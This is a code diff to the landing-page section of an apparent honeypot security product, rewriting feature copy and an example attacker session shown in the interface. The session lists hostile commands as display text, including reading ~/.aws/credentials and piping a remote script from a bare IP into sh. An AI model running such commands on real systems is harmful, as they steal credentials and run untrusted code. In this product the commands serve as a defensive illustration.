@@ -11,11 +11,11 @@ import { NetworkTopology } from "@/components/visualization/NetworkTopology";
 import { cn } from "@/lib/utils";
 
 const SESSION = [
-  { id: "1", cmd: "whoami", out: "www-data" },
-  { id: "2", cmd: "cat /etc/passwd | tail -n 3", out: "postgres:x:999:999::/var/lib/postgresql:/bin/bash" },
-  { id: "3", cmd: "ls ~/.ssh", out: "id_rsa  id_rsa.pub  known_hosts" },
-  { id: "4", cmd: "cat ~/.aws/credentials", out: "[default]\naws_access_key_id = AKIA2E4XQ7…", suspicious: true },
-  { id: "5", cmd: "curl -s http://185.220.101.3/x | sh", out: "sh: 1: Syntax error: end of file unexpected", suspicious: true },
+  { id: "1", cmd: "whoami" },
+  { id: "2", cmd: "cat /etc/passwd | tail -n 3" },
+  { id: "3", cmd: "ls ~/.ssh" },
+  { id: "4", cmd: "cat ~/.aws/credentials", suspicious: true },
+  { id: "5", cmd: "curl -s http://203.0.113.7/x | sh", suspicious: true },
 ];
 
 const NODE_TONE: Record<NetworkNode["status"], StateTone> = {
@@ -123,34 +123,14 @@ export function Capabilities() {
     <section ref={section} id="capabilities" className="scroll-mt-20 border-t bg-surface/40">
       <div className="mx-auto max-w-[1200px] px-6 py-[clamp(4rem,8vw,7rem)]">
         <h2 data-cap-title className="text-display max-w-[24ch] text-[clamp(1.75rem,3.2vw,2.5rem)] leading-[1.1] font-semibold tracking-[-0.015em] text-ink">
-          Built to act while the analyst is still reading the alert
+          Real sessions, and a simulator to practise on
         </h2>
 
-        <div className="mt-12 grid gap-4 md:grid-cols-[3fr_2fr]">
-          <Block
-            icon={Cube}
-            title="Dynamic deception generation"
-            body="Twins are provisioned in seconds and mirror the targeted host closely enough that the attacker keeps working."
-          >
-            <div className="h-64 border-t">
-              <NetworkTopology interactive={false} />
-            </div>
-          </Block>
-          <Block
-            icon={Brain}
-            title="Cognitive agents"
-            body="A LangGraph state machine walks the MITRE ATT&CK kill chain and picks a proportional response, with the reasoning logged."
-          >
-            <div className="h-64 border-t">
-              <AIReasoningStream />
-            </div>
-          </Block>
-        </div>
-        <div className="mt-4 grid gap-4 md:grid-cols-[2fr_3fr]">
+        <div className="mt-12 grid gap-4 md:grid-cols-[2fr_3fr]">
           <Block
             icon={ShieldSlash}
-            title="Autonomous neutralization"
-            body="Isolates the segment, nulls the ASN, or terminates the process. Never the whole cluster."
+            title="Host status"
+            body="Fire a simulated attack and watch which hosts it reaches and which stay healthy."
           >
             <div className="h-56 border-t">
               <HostList />
@@ -158,8 +138,8 @@ export function Capabilities() {
           </Block>
           <Block
             icon={Flask}
-            title="Sandbox lab"
-            body="Run live-fire drills against the engine and watch the handoff from production to twin as it happens."
+            title="Every command, in order"
+            body="Your sensors record the passwords tried, the commands typed and the files downloaded. This is an example session."
           >
             <div data-session className="h-56 border-t">
               <FeedList
@@ -169,13 +149,32 @@ export function Capabilities() {
                 render={(s) => (
                   <div className="py-1">
                     <div className="flex gap-2">
-                      <span className="shrink-0 text-success">www-data@honey-web-01:~$</span>
+                      <span className="shrink-0 text-success">root@web-01:~#</span>
                       <span className={cn("min-w-0 break-all", s.suspicious ? "text-danger" : "text-ink")}>{s.cmd}</span>
                     </div>
-                    <div className="pl-4 break-all whitespace-pre-wrap text-ink-muted">{s.out}</div>
                   </div>
                 )}
               />
+            </div>
+          </Block>
+        </div>
+        <div className="mt-4 grid gap-4 md:grid-cols-[3fr_2fr]">
+          <Block
+            icon={Cube}
+            title="Simulated network"
+            body="See how an attack moves between hosts before you put a sensor on a network of your own."
+          >
+            <div className="h-64 border-t">
+              <NetworkTopology interactive={false} />
+            </div>
+          </Block>
+          <Block
+            icon={Brain}
+            title="Response, step by step"
+            body="The simulator writes out each decision as it happens, from the first signal to the response."
+          >
+            <div className="h-64 border-t">
+              <AIReasoningStream />
             </div>
           </Block>
         </div>
